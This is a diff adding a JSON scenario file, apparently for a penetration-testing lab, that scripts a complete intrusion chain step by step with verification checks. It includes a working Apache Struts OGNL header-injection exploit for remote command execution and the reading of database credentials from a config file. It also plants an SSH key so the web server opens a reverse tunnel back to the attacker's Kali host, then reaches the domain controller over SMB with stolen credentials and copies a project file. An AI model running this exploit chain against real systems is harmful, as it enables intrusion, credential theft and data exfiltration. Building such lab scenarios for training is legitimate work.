@@ -1,0 +1,77 @@
+{
+  "steps": [
+    {
+      "title": "Scan the company from outside",
+      "on_node": "kali",
+      "command": "nmap -Pn -n --open -p 22,80,445,3306,3389,8080 fw01 web01 db01 DC01 WKS01 WKS02 | tee /tmp/scan.txt",
+      "verify": {
+        "kind": "exec",
+        "on_node": "kali",
+        "command": "[ $(grep -c '/tcp *open' /tmp/scan.txt) -eq 1 ] && grep -q '^80/tcp *open' /tmp/scan.txt"
+      }
+    },
+    {
+      "title": "Run a command on the web server through the hole in the shop",
+      "on_node": "kali",
+      "command": "cat > /tmp/shop-run.py <<'PY'\nimport base64, subprocess, sys\ncmd = \"echo \" + base64.b64encode(sys.argv[1].encode()).decode() + \"|base64 -d|bash\"\nognl = (\"%{(#n='multipart/form-data').(#d=@ognl.OgnlContext@DEFAULT_MEMBER_ACCESS).\"\n        \"(#_memberAccess?(#_memberAccess=#d):((#c=#context['com.opensymphony.xwork2.ActionContext.container']).\"\n        \"(#u=#c.getInstance(@com.opensymphony.xwork2.ognl.OgnlUtil@class)).(#u.getExcludedPackageNames().clear()).\"\n        \"(#u.getExcludedClasses().clear()).(#context.setMemberAccess(#d)))).(#a={'/bin/bash','-c','\" + cmd + \"'}).\"\n        \"(#p=new java.lang.ProcessBuilder(#a)).(#p.redirectErrorStream(true)).(#q=#p.start()).\"\n        \"(#o=@org.apache.struts2.ServletActionContext@getResponse().getOutputStream()).\"\n        \"(@org.apache.commons.io.IOUtils@copy(#q.getInputStream(),#o)).(#o.flush())}\")\nsys.exit(subprocess.run([\"curl\", \"-s\", \"-m\", \"60\", \"-H\", \"Content-Type: \" + ognl, \"http://fw01/showcase/index.action\"]).returncode)\nPY\npython3 /tmp/shop-run.py 'id; hostname' | tee /tmp/first.txt",
+      "verify": {
+        "kind": "exec",
+        "on_node": "kali",
+        "command": "grep -q 'uid=0' /tmp/first.txt && grep -qx web01 /tmp/first.txt"
+      }
+    },
+    {
+      "title": "Read the shop's settings",
+      "on_node": "kali",
+      "command": "python3 /tmp/shop-run.py 'cat /opt/shop/db.properties' | tee /tmp/settings.txt",
+      "verify": {
+        "kind": "exec",
+        "on_node": "kali",
+        "command": "grep -q 'db.password=Shop-Reader-19' /tmp/settings.txt"
+      }
+    },
+    {
+      "title": "Use them on the database, which only the web server can reach",
+      "on_node": "kali",
+      "command": "python3 /tmp/shop-run.py \"MYSQL_PWD=Shop-Reader-19 mysql -h db01 -u shop -t -e 'SELECT * FROM shop.staff'\" | tee /tmp/staff.txt",
+      "verify": {
+        "kind": "exec",
+        "on_node": "kali",
+        "command": "grep carol /tmp/staff.txt | grep -qF 'Spring2025!'"
+      }
+    },
+    {
+      "title": "Open a way in: the web server connects back to Kali",
+      "on_node": "kali",
+      "command": "mkdir -p /run/sshd /root/.ssh; [ -f /root/.ssh/lab-tunnel ] || ssh-keygen -q -t ed25519 -N '' -f /root/.ssh/lab-tunnel; grep -qF \"$(cat /root/.ssh/lab-tunnel.pub)\" /root/.ssh/authorized_keys 2>/dev/null || cat /root/.ssh/lab-tunnel.pub >> /root/.ssh/authorized_keys; chmod 700 /root/.ssh; chmod 600 /root/.ssh/authorized_keys; [ -f /etc/ssh/ssh_host_ed25519_key ] || ssh-keygen -A; pgrep -x sshd >/dev/null || /usr/sbin/sshd; K=$(base64 -w0 /root/.ssh/lab-tunnel); python3 /tmp/shop-run.py \"echo $K | base64 -d > /tmp/.k; chmod 600 /tmp/.k; setsid ssh -N -i /tmp/.k -R 127.0.0.1:1080 -o ExitOnForwardFailure=yes -o StrictHostKeyChecking=no -o UserKnownHostsFile=/dev/null root@kali </dev/null >/dev/null 2>&1 & sleep 4; echo started\"",
+      "verify": {
+        "kind": "exec",
+        "on_node": "kali",
+        "command": "timeout 40 proxychains4 -q -f /etc/proxychains-lab.conf nc -z -w 20 DC01 445"
+      }
+    },
+    {
+      "title": "Log in to the domain controller as Carol and find the shares",
+      "on_node": "kali",
+      "command": "proxychains4 -q -f /etc/proxychains-lab.conf smbclient -L //DC01 -U 'LABFORGE/carol%Spring2025!' | tee /tmp/shares.txt",
+      "verify": {
+        "kind": "exec",
+        "on_node": "kali",
+        "command": "grep -q Projects /tmp/shares.txt"
+      }
+    },
+    {
+      "title": "Take the project file",
+      "on_node": "kali",
+      "command": "rm -f /tmp/nightjar.txt; proxychains4 -q -f /etc/proxychains-lab.conf smbclient //DC01/Projects -U 'LABFORGE/carol%Spring2025!' -c 'get nightjar.txt /tmp/nightjar.txt'",
+      "verify": {
+        "kind": "exec",
+        "on_node": "kali",
+        "command": "grep -q LAB-NIGHTJAR-7741 /tmp/nightjar.txt"
+      }
+    }
+  ],
+  "break": {
+    "stop": "web01"
+  }
+}
